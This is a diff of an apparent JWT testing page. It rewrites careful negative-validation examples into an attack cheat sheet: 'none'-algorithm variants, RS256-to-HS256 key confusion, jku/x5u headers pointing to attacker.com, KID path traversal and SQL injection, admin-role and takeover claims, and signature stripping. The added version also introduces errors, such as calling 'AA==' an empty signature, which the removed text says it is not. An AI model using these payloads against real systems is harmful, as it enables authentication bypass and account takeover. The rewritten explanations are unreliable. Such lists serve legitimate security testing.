@@ -40,43 +40,41 @@ Header and claim objects below are components, not complete signed tokens. Encod
 
 <details open>
 
-<summary>Algorithm Handling</summary>
+<summary>Algorithm Attacks</summary>
 
-Only lowercase `none` is the registered unsigned algorithm. The case variants are deliberately invalid inputs for checking rejection, not interchangeable valid identifiers. Algorithm-confusion checks require a validator that accepts an RSA public key as an HMAC key.
-
-{% code title="Unsigned-token header" overflow="wrap" %}
-```json
+{% code title="None algorithm — remove signature" overflow="wrap" %}
+```text
 {"alg":"none","typ":"JWT"}
 ```
 {% endcode %}
 
-{% code title="Capitalized unsigned algorithm" overflow="wrap" %}
-```json
+{% code title="None with capital N" overflow="wrap" %}
+```text
 {"alg":"None","typ":"JWT"}
 ```
 {% endcode %}
 
-{% code title="Uppercase unsigned algorithm" overflow="wrap" %}
-```json
+{% code title="None in all caps" overflow="wrap" %}
+```text
 {"alg":"NONE","typ":"JWT"}
 ```
 {% endcode %}
 
-{% code title="Mixed-case unsigned algorithm" overflow="wrap" %}
-```json
+{% code title="None mixed case" overflow="wrap" %}
+```text
 {"alg":"nOnE","typ":"JWT"}
 ```
 {% endcode %}
 
-{% code title="RS256-to-HS256 key confusion" overflow="wrap" %}
+{% code title="Algorithm confusion: RS256 → HS256" overflow="wrap" %}
 ```text
-{"alg":"HS256","typ":"JWT"} signed using RSA public-key bytes as the HMAC key
+{"alg":"HS256","typ":"JWT"} signed with RSA public key
 ```
 {% endcode %}
 
-{% code title="RS384-to-HS384 key confusion" overflow="wrap" %}
+{% code title="Algorithm confusion: RS384 → HS384" overflow="wrap" %}
 ```text
-{"alg":"HS384","typ":"JWT"} signed using RSA public-key bytes as the HMAC key
+{"alg":"HS384","typ":"JWT"} signed with RS384 public key
 ```
 {% endcode %}
 
@@ -84,36 +82,34 @@ Only lowercase `none` is the registered unsigned algorithm. The case variants ar
 
 <details open>
 
-<summary>Header-Supplied Keys</summary>
+<summary>Key Injection</summary>
 
-{% code title="Embedded symmetric JWK" overflow="wrap" %}
-```json
-{"alg":"HS256","typ":"JWT","jwk":{"kty":"oct","k":"cHJvYmU"}}
+{% code title="JWK header injection (embedded key)" overflow="wrap" %}
+```text
+{"alg":"HS256","typ":"JWT","jwk":{"kty":"oct","k":"<attacker-key>"}}
 ```
 {% endcode %}
 
-Here `k` is unpadded Base64url for the illustrative bytes `probe`, not a literal key string. Sign the token using those same bytes; this weak demonstration key only tests whether a validator incorrectly trusts a header-supplied key.
-
-{% code title="External JWKS location" overflow="wrap" %}
-```json
-{"alg":"RS256","typ":"JWT","jku":"https://callback.example/.well-known/jwks.json"}
+{% code title="JKU header injection (remote JWKS)" overflow="wrap" %}
+```text
+{"alg":"RS256","typ":"JWT","jku":"https://attacker.com/.well-known/jwks.json"}
 ```
 {% endcode %}
 
-{% code title="External certificate location" overflow="wrap" %}
-```json
-{"alg":"RS256","typ":"JWT","x5u":"https://callback.example/key.crt"}
+{% code title="X5U header injection (remote cert)" overflow="wrap" %}
+```text
+{"alg":"RS256","typ":"JWT","x5u":"https://attacker.com/key.crt"}
 ```
 {% endcode %}
 
-{% code title="KID path traversal value" overflow="wrap" %}
-```json
+{% code title="KID path traversal (empty key)" overflow="wrap" %}
+```text
 {"alg":"HS256","typ":"JWT","kid":"../../dev/null"}
 ```
 {% endcode %}
 
-{% code title="KID SQL expression" overflow="wrap" %}
-```json
+{% code title="KID SQL injection" overflow="wrap" %}
+```text
 {"alg":"HS256","typ":"JWT","kid":"key' UNION SELECT 'secret'--"}
 ```
 {% endcode %}
@@ -122,36 +118,34 @@ Here `k` is unpadded Base64url for the illustrative bytes `probe`, not a literal
 
 <details open>
 
-<summary>Claim Changes</summary>
+<summary>Claim Manipulation</summary>
 
-Preserve the surrounding token structure and vary one claim at a time. Role and email fields are application-specific; issuer and audience must match the application's expected values.
-
-{% code title="Privileged subject and role" overflow="wrap" %}
-```json
-{"sub":"admin","role":"admin","iat":1700000000}
+{% code title="Change subject/role to admin" overflow="wrap" %}
+```text
+{"sub":"admin","role":"admin","iat":...}
 ```
 {% endcode %}
 
-{% code title="Long-lived expiration" overflow="wrap" %}
-```json
+{% code title="Set expiry far in the future" overflow="wrap" %}
+```text
 {"exp":9999999999}
 ```
 {% endcode %}
 
-{% code title="Subject and email mismatch" overflow="wrap" %}
-```json
-{"sub":"victim","email":"other@example.test"}
+{% code title="Change email claim for account takeover" overflow="wrap" %}
+```text
+{"sub":"victim","email":"attacker@evil.com"}
 ```
 {% endcode %}
 
-{% code title="Issuer substitution" overflow="wrap" %}
-```json
+{% code title="Spoof issuer claim" overflow="wrap" %}
+```text
 {"iss":"trusted-issuer"}
 ```
 {% endcode %}
 
-{% code title="Audience substitution" overflow="wrap" %}
-```json
+{% code title="Change audience to privileged service" overflow="wrap" %}
+```text
 {"aud":"admin-panel"}
 ```
 {% endcode %}
@@ -160,31 +154,27 @@ Preserve the surrounding token structure and vary one claim at a time. Role and 
 
 <details open>
 
-<summary>Signature Validation</summary>
+<summary>Signature Bypass</summary>
 
-The token strings are concrete negative-validation examples. The HMAC-secret entries describe signing candidates rather than ready-made tokens; generate a signature over the exact encoded header and payload before comparing acceptance.
-
-{% code title="Two-part compact token" overflow="wrap" %}
+{% code title="Strip signature entirely" overflow="wrap" %}
 ```text
-eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJkZW1vIn0
+eyJ...eyJ...  (no signature part)
 ```
 {% endcode %}
 
-{% code title="Empty signature segment" overflow="wrap" %}
+{% code title="Empty signature (base64 padding)" overflow="wrap" %}
 ```text
-eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJkZW1vIn0.
+eyJ...eyJ...AA==
 ```
 {% endcode %}
 
-The first example omits the third segment and is malformed. The second retains all three segments but supplies an empty HS256 signature; it should fail signature verification. Both encode `{"sub":"demo"}`. An unsigned `none` token also has a trailing dot, but requires a different header. `AA==` encodes a zero byte with padding; it is not an empty signature.
-
-{% code title="Empty HMAC secret" overflow="wrap" %}
+{% code title="Weak/empty secret key test" overflow="wrap" %}
 ```text
 Sign with empty string as secret
 ```
 {% endcode %}
 
-{% code title="Common HMAC secrets" overflow="wrap" %}
+{% code title="Common weak secrets wordlist" overflow="wrap" %}
 ```text
 Sign with "secret", "password", "123456"
 ```
